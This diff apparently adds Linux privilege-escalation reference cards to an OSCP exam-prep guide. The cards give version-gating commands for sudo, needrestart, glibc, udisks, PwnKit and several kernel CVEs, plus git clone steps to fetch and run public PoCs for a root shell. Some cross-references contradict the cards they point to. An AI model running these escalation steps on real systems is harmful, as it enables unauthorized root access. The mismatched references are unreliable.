+rpm -q --qf '%{NAME}-%{VERSION}-%{RELEASE}.%{ARCH}\n' sudo 2&gt;/dev/null
+# Harmless validation against a controlled directory (proves the chroot path is
+# reachable; a permission/config error here means the path is NOT exploitable):
+mkdir -p /tmp/chroot-test
+sudo --chroot /tmp/chroot-test /bin/id 2&gt;&amp;1 | head -n 5
+# If sudo refuses the chroot (or the version is outside 1.9.14–1.9.17), this card
+# is version-gate only — no validated exploit in this file. Park it.
+# NOTE: a bare '1.9.17' with no distro revision is INCONCLUSIVE — distros backport
+# the fix without the p1 suffix. Check the full package revision (apt-cache policy sudo).</code></pre>
+<p>Primary: <a data-pre-exam-only href="https://www.openwall.com/lists/oss-security/2025/06/30/3" target="_blank" rel="noopener noreferrer">https://www.openwall.com/lists/oss-security/2025/06/30/3 ↗</a></p>
+
+<h3>CVE-2025-32462 — sudo <code>--host</code> rule bypass</h3>
+<div class="v16Cve"><b>ACCESS: LOCAL · PRIV: user listed in sudoers · RESULT: potential EoP</b><br>Disclosed 30 Jun 2025 · CVSS 2.8. Affected upstream 1.8.8 through 1.9.17; fixed in 1.9.17p1. Relevant only when host-specific sudoers rules make another host more permissive. <code>ALL</code>-host rules do not create the special condition.</div>
+<pre class="ref-code"><code class="language-bash">sudo -l
+sudo -l | grep -i host  # take the hostname from a sudoers line listing a host other than this one
+sudo -l --host=&lt;OTHER_HOSTNAME&gt;  # validation only if a host-specific sudoers clue exists; -h is help, NOT host</code></pre>
+<p>Primary: <a data-pre-exam-only href="https://www.openwall.com/lists/oss-security/2025/06/30/2" target="_blank" rel="noopener noreferrer">https://www.openwall.com/lists/oss-security/2025/06/30/2 ↗</a></p>
+
+<h3>needrestart family — CVE-2024-48990 / 48991 / 48992 / 10224 / 11003</h3>
+<div class="v16Cve high"><b>ACCESS: LOCAL · PRIV: unprivileged user · RESULT: ROOT EoP</b><br>Qualys reported five needrestart LPE issues (disclosed 19 Nov 2024; all five CVSS 7.8; fixed 3.8; present since 0.8, Apr 2014; default on Ubuntu Server ≥21.04; Qualys published no PoC) affecting versions before 3.8. 48990 PYTHONPATH · 48991 interpreter race · 48992 RUBYLIB · 10224 ScanDeps "cmd|" filename · 11003 ScanDeps eval(). Check the distro package revision and whether needrestart/interpreter scanning is actually present.</div>
+<pre class="ref-code"><code class="language-bash">command -v needrestart
+needrestart -v 2&gt;&amp;1 | head
+dpkg-query -W -f='${Package} ${Version}\n' needrestart 2&gt;/dev/null
+apt-cache policy needrestart 2&gt;/dev/null
+# Trigger condition to test: needrestart must actually RUN as a privileged process
+# with attacker-influenced interpreter/environment input. Look for the trigger first:
+command -v needrestart || echo "needrestart not installed — park it (default on Ubuntu Server ≥21.04 only)"
+grep -R -i 'needrestart' /etc/apt/apt.conf.d/ 2&gt;/dev/null | head  # apt/dpkg hooks are the real trigger, not cron/systemd
+grep -R 'needrestart' /etc/cron* /etc/crontab /etc/systemd /usr/lib/systemd 2&gt;/dev/null | head
+ps auxww | grep -i needrestart | grep -v grep
+# No privileged trigger found = triage only. Do not chase the version match alone.</code></pre>
+<p>Primary: <a data-pre-exam-only href="https://blog.qualys.com/vulnerabilities-threat-research/2024/11/19/qualys-tru-uncovers-five-local-privilege-escalation-vulnerabilities-in-needrestart" target="_blank" rel="noopener noreferrer">https://blog.qualys.com/vulnerabilities-threat-research/2024/11/19/qualys-tru-uncovers-five-local-privilege-escalation-vulnerabilities-in-needrestart ↗</a></p>
+
+<h3>CVE-2023-4911 — Looney Tunables / glibc <code>ld.so</code></h3>
+<div class="v16Cve"><b>ACCESS: LOCAL · PRIV: LOW · RESULT: ROOT EoP · COMPONENT: glibc dynamic loader</b><br>Disclosed 3 Oct 2023 · CVSS 7.8 · glibc 2.34–2.38 affected, fixed upstream 2.39. Qualys demonstrated local root on default Fedora, Ubuntu and Debian installations. Musl-based systems such as Alpine are outside that glibc path. Package backports matter — check the libc6 package revision, not just the upstream number. Ubuntu 22.04 fixed libc6 is 2.35-0ubuntu3.8 (USN-6244-1); check your release's USN.</div>
+<pre class="ref-code"><code class="language-bash">ldd --version 2&gt;&amp;1 | head
+dpkg-query -W -f='${Package} ${Version}\n' libc6 2&gt;/dev/null
+rpm -q --qf '%{NAME}-%{VERSION}-%{RELEASE}.%{ARCH}\n' glibc 2&gt;/dev/null
+# Tunable-env check: the flaw is triggered through GLIBC_TUNABLES processing.
+env | grep -i -E 'GLIBC_TUNABLES|LD_' ; echo "GLIBC_TUNABLES=${GLIBC_TUNABLES:-<unset>}"
+# Gate: a setuid binary linked against the vulnerable libc6 revision is required —
+# find / -perm -4000 -type f 2>/dev/null, then ldd each candidate and match the libc6
+# revision above. An empty GLIBC_TUNABLES is normal on every host, vulnerable or not.
+# No PoC invocation is recorded in this file — use the Qualys write-up's PoC
+# (linked below) only after the glibc version above matches a vulnerable build.
+# Otherwise mark this card "triage only".</code></pre>
+<p>Primary: <a data-pre-exam-only href="https://blog.qualys.com/vulnerabilities-threat-research/2023/10/03/cve-2023-4911-looney-tunables-local-privilege-escalation-in-the-glibcs-ld-so" target="_blank" rel="noopener noreferrer">https://blog.qualys.com/vulnerabilities-threat-research/2023/10/03/cve-2023-4911-looney-tunables-local-privilege-escalation-in-the-glibcs-ld-so ↗</a></p>
+
+<h3>CVE-2025-6018 + CVE-2025-6019 — PAM <code>allow_active</code> → libblockdev/udisks root chain</h3>
+<div class="v16Cve high"><b>ACCESS: LOCAL · RESULT: chained ROOT EoP</b><br>CVE-2025-6018 is a SUSE/openSUSE PAM path to <code>allow_active</code>; CVE-2025-6019 is a libblockdev/udisks LPE requiring <code>allow_active</code> context. Disclosed 17 Jun 2025 · fixed libblockdev 3.3.1 upstream (distro packages vary). Qualys demonstrated the second flaw across Ubuntu, Debian, Fedora and openSUSE, but the chain prerequisites differ by distro: 6018 is SUSE-only PAM config; 6019 alone works wherever udisks2 runs.</div>
+<pre class="ref-code"><code class="language-bash">cat /etc/os-release
+echo "XDG_SESSION_ID=${XDG_SESSION_ID:-<unset — expected in a non-interactive reverse shell>}"
+loginctl list-sessions 2&gt;/dev/null
+SID="${XDG_SESSION_ID:-$(loginctl list-sessions 2>/dev/null | grep " $UID " | awk 'NR==1{print $1}')}"
+[ -n "$SID" ] || echo "no session for this user — park it"
+loginctl show-session "$SID" 2&gt;/dev/null | grep -E 'Active|Remote|State'
+# What proves allow_active context: a listed session with Active=yes and
+# Remote=no for a session owned by (or visible to) the current user. An empty
+# result with an unset XDG_SESSION_ID proves NOTHING — do not read it as "no session".
+dpkg-query -W -f='${Package} ${Version}\n' udisks2 'libblockdev*' 2&gt;/dev/null
+rpm -q udisks2 libblockdev 2&gt;/dev/null
+systemctl status udisks2 --no-pager 2&gt;/dev/null</code></pre>
+<p>Primary: <a data-pre-exam-only href="https://blog.qualys.com/vulnerabilities-threat-research/2025/06/17/qualys-tru-uncovers-chained-lpe-suse-15-pam-to-full-root-via-libblockdev-udisks" target="_blank" rel="noopener noreferrer">https://blog.qualys.com/vulnerabilities-threat-research/2025/06/17/qualys-tru-uncovers-chained-lpe-suse-15-pam-to-full-root-via-libblockdev-udisks ↗</a></p>
+
+<p><b>regreSSHion (CVE-2024-6387) moved to enumeration §4.2.</b> Remote unauthenticated OpenSSH RCE (race) — not Linux LPE. Full card in <code>02-enumeration.html</code> §4.2 (SSH, port 22); do not burn privesc time on it.</p>
+</details>
+
+<p><strong>Unverified kernel-research cards (9.3–9.9) live at the end of the Linux sections, after 9.28/9.29 — kernel is LAST (see 9.32).</strong> Start at 9.11, not here. The moved cards are: GhostLock (9.24), DirtyFrag (9.25), DirtyClone (9.26), Bad-epoll (9.27), Fragnesia (9.28), OVSwrap (9.29), Pack2TheRoot (9.30) — all UNVERIFIED / triage only.</p>
+<details id="ref-12-1-copy-fail-cve-2026-31431">
+<summary>9.22 Copy Fail — CVE-2026-31431</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Use this only when kernel version evidence matches Copy Fail and local shell is in hand.</p><p><b>If it fails:</b> If it fails, the kernel is patched or not the vulnerable range; return to configuration privesc.</p></div>
+<ul>
+<li>Theori PoC: <a data-pre-exam-only href="https://github.com/theori-io/copy-fail-CVE-2026-31431" target="_blank" rel="noopener noreferrer">https://github.com/theori-io/copy-fail-CVE-2026-31431 ↗</a></li>
+<li>Alternate Python PoC:
+<a data-pre-exam-only href="https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py" target="_blank" rel="noopener noreferrer">https://github.com/danielino/copy-fail-CVE-2026-31431/blob/main/copy_fail_exp.py ↗</a></li>
+</ul>
+<p>Linux kernel local privilege escalation research/PoCs. Verify the exact
+kernel/distro build and prerequisites.</p>
+<p><b>UNVERIFIED / triage only — verify before use.</b> Affected (per the PoC repos): kernels from 4.14; fixed in 5.10.254 / 5.15.204 / 6.1.170 / 6.6.137 / 6.12.85 — confirm the exact fixed kernel for the target distro against NVD before use. Check first: <code>uname -r; lsmod | grep algif_aead</code> (the <code>AF_ALG</code>/<code>algif_aead</code> path is a prerequisite). The <code>danielino</code> fork is unverified vs the Theori PoC — treat it as unverified.</p>
+<pre class="ref-code"><code class="language-bash"># No verified runnable invocation is recorded in this file — do not start here
+# on a version match alone. If the gate above passes, work from the Theori repo:
+git clone https://github.com/theori-io/copy-fail-CVE-2026-31431
+cd copy-fail-CVE-2026-31431
+ls -la; cat README.md 2&gt;/dev/null | head -n 60
+# Run ONLY the entry point the repo README names for this kernel, in a second
+# shell (see 9.32 recovery plan). Expected success signal: the PoC prints a
+# root shell / uid=0(id) — anything else is not a pass. If the README names no
+# entry point that matches this kernel, park the CVE.</code></pre>
+</details>
+<details id="ref-12-2-pkexec-pwnkit-cve-2021-4034">
+<summary>9.23 pkexec / PwnKit — CVE-2021-4034</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Use this when pkexec is present and the polkit version predates the PwnKit fix.</p><p><b>Needs:</b> local shell and a writable directory to stage in.</p></div>
+<p>Reference: <a data-pre-exam-only href="https://github.com/ly4k/PwnKit" target="_blank" rel="noopener noreferrer">https://github.com/ly4k/PwnKit ↗</a></p>
+<pre class="ref-code"><code class="language-bash">which pkexec
+pkexec --version 2&gt;/dev/null
+dpkg -l policykit-1 2&gt;/dev/null
+rpm -q polkit 2&gt;/dev/null
+</code></pre>
+<pre class="ref-code"><code class="language-bash"># If the version check above shows a vulnerable polkit, run the linked PoC:
+git clone https://github.com/ly4k/PwnKit
+cd PwnKit
+make 2&gt;/dev/null || gcc -o PwnKit PwnKit.c 2&gt;/dev/null || ls -la
+# Read the repo README first — use the entry point it names for this build.
+# Expected success signal: the PoC drops you into a root shell (id shows uid=0(root)).
+# If the build fails or the README names a different entry point, follow the README.</code></pre>
+<p>Verify distro patch/backport status before assuming vulnerability. Version match alone is not exploitability — if no PoC invocation in the repo matches this build, mark the card "triage only" and move on.</p>
+</details>
+<details id="ref-12-3-ghostlock-smb-availability-research">
+<summary>9.24 GhostLock — SMB Availability Research</summary>
+<p>Reference: <a data-pre-exam-only href="https://github.com/kimd155/ghostlock" target="_blank" rel="noopener noreferrer">https://github.com/kimd155/ghostlock ↗</a></p>
+<p><strong>Classification note:</strong> GhostLock is not a Linux LPE CVE; it is SMB
+availability research. Preserved here as requested.</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (9.31) for the full unverified-research list.</p>
+</details>
+<details id="ref-12-4-dirtyfrag">
+<summary>9.25 DirtyFrag</summary>
+<p>Reference: <a data-pre-exam-only href="https://github.com/V4bel/dirtyfrag" target="_blank" rel="noopener noreferrer">https://github.com/V4bel/dirtyfrag ↗</a></p>
+<p>Preserved as a Linux kernel privilege-escalation research reference.
+Validate affected kernels and prerequisites.</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (9.31).</p>
+</details>
+<details id="ref-12-5-dirtyclone-cve-2026-43503">
+<summary>9.26 DirtyClone — CVE-2026-43503</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Use this only when kernel evidence matches DirtyClone and you already have a local shell.</p></div>
+<p>Reference: <a data-pre-exam-only href="https://github.com/entra1337/DirtyClone" target="_blank" rel="noopener noreferrer">https://github.com/entra1337/DirtyClone ↗</a></p>
+<p>Python PoC for Linux kernel LPE via page-cache corruption. Verify exact
+affected kernel/build and prerequisites.</p>
+<p><b>UNVERIFIED / triage only — verify before use.</b> Hard gate: exploitation requires <code>CAP_NET_ADMIN</code> to configure a loopback IPsec tunnel, and is blocked by AppArmor on Ubuntu 24.04+. Check first: <code>capsh --print | grep -i '^Current:'  # effective set, not the bounding set; unshare -Urn id</code> — if that fails, park it.</p>
+<pre class="ref-code"><code class="language-bash">capsh --print | grep -i '^Current:'  # effective set, not the bounding set
+unshare -Urn id
+# Expected outputs — read them correctly:
+#   Current: shows cap_net_admin in the EFFECTIVE set  → prerequisite present
+#   unshare -Urn id prints uid=0(root)             → user-NAMESPACE root ONLY
+# User-namespace root is NOT host root — this only proves the namespace
+# prerequisite. It does not prove the DirtyClone exploit works here.</code></pre>
+</details>
+<details id="ref-12-6-bad-epoll">
+<summary>9.27 Bad-epoll</summary>
+<p>Reference: <a data-pre-exam-only href="https://github.com/J-jaeyoung/bad-epoll" target="_blank" rel="noopener noreferrer">https://github.com/J-jaeyoung/bad-epoll ↗</a></p>
+<p>Preserved as a kernel exploitation research reference. Confirm affected
+versions and prerequisites.</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (9.31).</p>
+</details>
+<details id="ref-12-7-fragnesia">
+<summary>9.28 Fragnesia</summary>
+<p>Reference:
+<a data-pre-exam-only href="https://github.com/v12-security/pocs/blob/main/fragnesia%2FREADME.md" target="_blank" rel="noopener noreferrer">https://github.com/v12-security/pocs/blob/main/fragnesia%2FREADME.md ↗</a></p>
+<p>Validate affected kernel versions, configuration and prerequisites.</p>
+<p><b>UNVERIFIED RESEARCH — do not start here.</b> No CVE, no affected/fixed version, no date in this file. See the appendix note at the end of the Linux sections (9.31).</p>
+</details>
+<details id="ref-12-8-ovswrap-cve-2026-64531">
+<summary>9.29 OVSwrap — CVE-2026-64531</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Use this only when the host matches OVSwrap prerequisites exactly.</p><p><b>Needs:</b> local shell and version evidence for the affected component.</p><p><b>Expected output:</b> Look for root id output after the PoC, not just a clean exit code.</p></div>
+<p>Reference: <a data-pre-exam-only href="https://github.com/HackSpeak/CVE-2026-64531" target="_blank" rel="noopener noreferrer">https://github.com/HackSpeak/CVE-2026-64531 ↗</a></p>
+<p>Linux kernel Open vSwitch LPE research PoC. Verify the required Open
+vSwitch/kernel functionality is present.</p>
+<p><b>UNVERIFIED / triage only — verify before use.</b> Gate first: <code>lsmod | grep openvswitch; unshare -Urn id</code> — exploitation needs an unprivileged user namespace and the OVS module/functionality present. The linked repo (<code>HackSpeak/CVE-2026-64531</code>) is not the discoverer's write-up — no primary source is given in this file, so treat the CVE as unverified until NVD/MSRC is checked.</p>
+<pre class="ref-code"><code class="language-bash"># lsmod misses OVS compiled INTO the kernel (not a loadable module) — fallback:
+grep -i openvswitch /boot/config-$(uname -r) 2&gt;/dev/null
+ls /sys/module/openvswitch 2&gt;/dev/null
+# If lsmod shows nothing AND both fallbacks show nothing, OVS is absent — park it.
+# If either fallback shows OVS, the lsmod-negative result was wrong — continue the gate.</code></pre>
+</details>
+<details id="ref-12-9-pack2theroot-cve-2026-41651">
+<summary>9.30 Pack2TheRoot — CVE-2026-41651</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Use this only when package tooling versions match Pack2TheRoot prerequisites.</p><p><b>Needs:</b> local shell and exact package manager version evidence.</p><p><b>Expected output:</b> Look for root execution proven by id, with the package state recorded.</p><p><b>If it fails:</b> If it fails, versions are patched; return to configuration vectors.</p></div>
+<p>Reference: <a data-pre-exam-only href="https://github.com/shibaaa204/Pack2TheRoot.git" target="_blank" rel="noopener noreferrer">https://github.com/shibaaa204/Pack2TheRoot.git ↗</a></p>
+<p>PackageKit LPE PoC. Verify the exact PackageKit version/configuration.</p>
+<p><b>UNVERIFIED / triage only — verify before use.</b> Same CVE as 9.23 — 9.23 is the canonical card; this card is a pointer only, not a second CVE. Gate: <code>pkcon --version</code> (affected PackageKit 1.0.2–1.3.4, fixed in 1.3.5); if 1.3.5 or higher, park it. See 9.16 for the NVD summary and 9.29 for the crash/recovery plan.</p>
+<pre class="ref-code"><code class="language-bash">pkcon --version | head -n 1
+# If the version is 1.3.5 or higher, park it — the CVE is fixed.
+# Second shell BEFORE any PoC attempt (the daemon can crash and strand you):
+command -v tmux &amp;&amp; tmux new -s second || echo "no tmux — open a second terminal tab instead"
+# In the second shell/session: save proof gathered so far, note the exact
+# PackageKit version, and only then run the PoC from the first shell.</code></pre>
+</details>
+<details id="ref-12-28-kernel-driver-package-cve-triage">
+<summary>9.31 Kernel / Driver / Package CVE Triage</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Use this only after configuration privesc is exhausted and exact versions are known.</p><p><b>Expected output:</b> Look for a CVE whose affected range, preconditions, and PoC all match this host.</p><p><b>If it fails:</b> If it fails triage, park kernel exploits and re-enumerate; wrong-kernel exploits crash boxes.</p></div>
+<blockquote>
+<p>✅ <strong>MANUAL EXPLOITATION MAY BE EXAM-COMPATIBLE</strong> · ! LAST RESORT · <code>[REQ:LOCAL_SHELL] [REQ:EXACT_BUILD] [REQ:CONFIG] [REQ:SAFE_RECOVERY]</code></p>
+</blockquote>
+<p><code>[LINUX:KERNEL]</code></p>
+<pre class="ref-code"><code class="language-bash">uname -a
+uname -r
+cat /etc/os-release
+cat /proc/version
+zcat /proc/config.gz 2>/dev/null | grep -i openvswitch || cat /boot/config-$(uname -r) 2&gt;/dev/null | grep -i openvswitch || echo "kernel config unavailable — check the kernel version instead"
+# `head` with no number shows 10 lines — the first 10 packages alphabetically
+# are almost never the package under triage. Grep for the packages that matter:
+dpkg -l 2&gt;/dev/null | grep -i -E 'linux-image|sudo|polkit|packagekit|needrestart|prisma'
+rpm -qa 2&gt;/dev/null | grep -i -E 'kernel|sudo|polkit|packagekit|needrestart|prisma'
+</code></pre>
+<p>Decision tree:</p>
+<pre class="ref-code"><code class="language-text">Exact distro/build
+      ↓
+Exact kernel/package revision
+      ↓
+Architecture
+      ↓
+Required feature/module/config
+      ↓
+Mitigations
+      ↓
+Public reproducer
+      ↓
+Local exploitability
+</code></pre>
+<p><strong>Do not use:</strong></p>
+<pre class="ref-code"><code class="language-text">"Kernel is in vulnerable range" = "exploit will work"
+</code></pre>
+<p>Distro backports and configuration frequently change exploitability.</p>
+<h3>2026 Linux LPE/CVE references</h3>
+<p><b>CVE Entry Standard (09 ref-cve-entry-standard): any row below missing affected/fixed versions + PoC status is marked UNVERIFIED.</b> Do not chase a row on exam day until its version gate is confirmed on the target.</p>
+<hr/>
+<table>
+<thead><tr><th>CVE</th><th>Component</th><th>Why it belongs in the checklist</th><th>Affected / fixed</th><th>Gate command</th></tr></thead>
+<tbody>
+<tr><td>CVE-2026-41651</td><td>PackageKit</td><td>Local root via PackageKit TOCTOU</td><td>Affected 1.0.2–1.3.4, fixed 1.3.5</td><td>See 9.16 (canonical card)</td></tr>
+<tr><td>CVE-2026-3888</td><td>snapd</td><td>Ubuntu local privilege escalation (snap-confine + tmpfiles race)</td><td>CVSS 7.8 · 17 Mar 2026 · fixed snapd 2.75 / 2.73+ubuntu24.04.2</td><td><code>snap version</code>; <code>ls -ld /tmp/.snap</code></td></tr>
+<tr><td>CVE-2026-8933</td><td>snap-confine</td><td>Set-capabilities LPE (CWE-250)</td><td>CVSS 7.8 · 21 Jul 2026 · fixed snapd 2.76.1 / 2.76+ubuntu24.04.1 · set-capabilities installs only</td><td><code>getcap $(command -v snap-confine)</code> — empty = setuid-root, not affected</td></tr>
+<tr><td>CVE-2026-15226</td><td>snapd/snap-confine</td><td>Seccomp setuid bypass — confined root escapes to unconfined root</td><td>CVSS 8.4 · 21 Jul 2026 · fixed snapd 2.76.1 / 2.76+ubuntu24.04.1</td><td><code>snap version</code> first</td></tr>
+<tr><td>CVE-2026-0271</td><td>Prisma Access Agent</td><td>Linux local privilege escalation if product is installed (CWE-732)</td><td>CVSS-B 8.5 (B = base; CVSS-BT 5.9 = base+temporal) · 10 Jun 2026 · Prisma Access Agent on Linux &lt;26.2.1 affected; fixed ≥26.2.1</td><td>Only if installed: <code>command -v prisma; dpkg -l | grep -i prisma; rpm -qa | grep -i prisma; find /opt /usr/local -iname '*prisma*' 2&gt;/dev/null</code> (dpkg alone misses rpm/snap//opt installs)</td></tr>
+<tr><td>CVE-2026-58302</td><td>LinuxCNC <code>rtapi_app</code></td><td>SUID-root shared-library loading leading to local root (CWE-22 path traversal → dlopen)</td><td>CVSS 8.4 · 30 Jun 2026 · linuxcnc-uspace &lt;2.9.9; fixed 2.9.9 · no public PoC at publication</td><td>Only if installed: <code>find / -name 'rtapi_app*' 2&gt;/dev/null</code> (no <code>-perm -4000</code> filter first — a non-SUID install still proves the product is present)</td></tr>
+<tr><td>CVE-2026-64531</td><td>Linux kernel Open vSwitch</td><td>OVSwrap — oversized nested action attrs; local user to root</td><td>Published 27 Jul 2026 · CVSS vector not recorded — check NVD</td><td><code>lsmod | grep -i openvswitch</code>; kernel version first; PoC: github.com/HackSpeak/CVE-2026-64531 (second PoC: 0xBlackash/CVE-2026-64531)</td></tr>
+<tr><td>CVE-2026-43433</td><td>Linux kernel Binder</td><td>NOT a standalone LPE — requires another Binder bug/primitive; reference only</td><td><b>UNVERIFIED</b> — no affected/fixed version in this file; check NVD</td><td>See the note below the table — do not pursue alone</td></tr>
+</tbody></table>
+<p><b>Dirty COW — CVE-2016-5195 (kernel &lt;4.8.3):</b> disclosed 19 Oct 2016 · CVSS 7.8 · fixed 4.8.3. Race on copy-on-write — overwrites read-only mappings (e.g. /etc/passwd, SUID binaries). Gate: <code>uname -r</code>.</p>
+<p><b>DirtyPipe — CVE-2022-0847 (kernel 5.8–5.16.11 / 5.15.25 / 5.10.102):</b> disclosed 7 Mar 2022 · CVSS 7.8 · fixed 5.16.11, 5.15.25, 5.10.102. Pipe-buffer flag bug — overwrites read-only file contents (SUID binary or /etc/passwd). Gate: <code>uname -r</code>. Full PoC steps in §9.23.</p>
+<p><b>CVE-2026-43433 — Linux kernel Binder — NOT a standalone LPE; requires another Binder bug/primitive. Reference only; do not pursue alone.</b> (In the LPE table above as a non-LPE reference — it is not a standalone local privilege escalation.)</p>
+<h3>Appendix — unverified research: do not start here</h3>
+<p>The following have <b>no CVE, no affected/fixed version and no date</b> in this file and are kept only as requested, not as exam starting points: GhostLock (9.24 — SMB availability, not LPE), DirtyFrag (9.25), Bad-epoll (9.27), Fragnesia (9.28). Verify each against its linked repo / NVD before any use, and only after every verified path above is exhausted.</p>
+<p>References:</p>
+<ul>
+<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-41651" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-41651 ↗</a></li>
+<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-3888" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-3888 ↗</a></li>
+<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-8933" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-8933 ↗</a></li>
+<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-15226" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-15226 ↗</a></li>
+<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-0271" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-0271 ↗</a></li>
+<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-58302" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-58302 ↗</a></li>
+<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-64531" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-64531 ↗</a></li>
+<li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-43433" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-43433 ↗</a></li>
+</ul>
+</details>
+<details id="ref-12-29-kernel-exploit-decision-rule">
+<summary>9.32 Kernel Exploit Decision Rule</summary>
+<div class="refFormatNotes"><p><b>When to use:</b> Use this before running any kernel exploit, as the go/no-go gate.</p><p><b>Expected output:</b> Look for four yes answers: version, preconditions, understandable PoC, revert plan.</p><p><b>If it fails:</b> If it fails the gate, do not run it; a crashed exam box costs more than a parked lead.</p></div>
+<p>Before compiling/running a kernel exploit:</p>
+<ul>
+<li>[ ] Exact kernel version confirmed</li>
+<li>[ ] Exact distro/build confirmed</li>
+<li>[ ] Architecture confirmed</li>
+<li>[ ] Required kernel feature present</li>
+<li>[ ] Required module present</li>
+<li>[ ] Exploit prerequisites satisfied</li>
+<li>[ ] Mitigations considered</li>
+<li>[ ] Public PoC/reproducer matches target</li>
+<li>[ ] Non-kernel paths already checked</li>
+<li>[ ] Recovery plan exists if the kernel crashes</li>
+</ul>
+<p><strong>Recovery plan (do this BEFORE running any kernel PoC):</strong> open a second shell / tmux session first so a crash does not strand you; save all proof gathered so far; note the exact kernel and distro build; only then run the PoC — and only with a way back (second session, saved evidence, known-good state). If the target crashes and you have no second shell, that machine's remaining time is lost.</p>
+<pre class="ref-code"><code class="language-bash"># Second session on KALI (tmux), before the PoC:
+command -v tmux &amp;&amp; tmux new -s exam2 || echo "no tmux — open a second terminal tab instead"
+# Inside tmux: Ctrl-b c opens a second window in the same session; Ctrl-b n/p switch.
+# Re-attach later: tmux attach -t exam2
+# The second shell must hold a LIVE second connection to the target (a second
+# reverse shell / SSH session), not just a second Kali terminal — a tmux window
+# alone does not survive the target crashing.</code></pre>
+<p><strong>OSCP rule:</strong> a reliable service/configuration privilege escalation is
+normally preferable to a fragile kernel exploit.</p>
+</details>
+<p><strong>Moved here from before 9.11:</strong> the cards below (9.3–9.9) are unverified kernel research. They sit after the kernel decision rule on purpose — do not start here.</p>
 <hr/>
 <span id="ref-c5-i-have-a-windows-shell-what-now-privesc"></span>
 
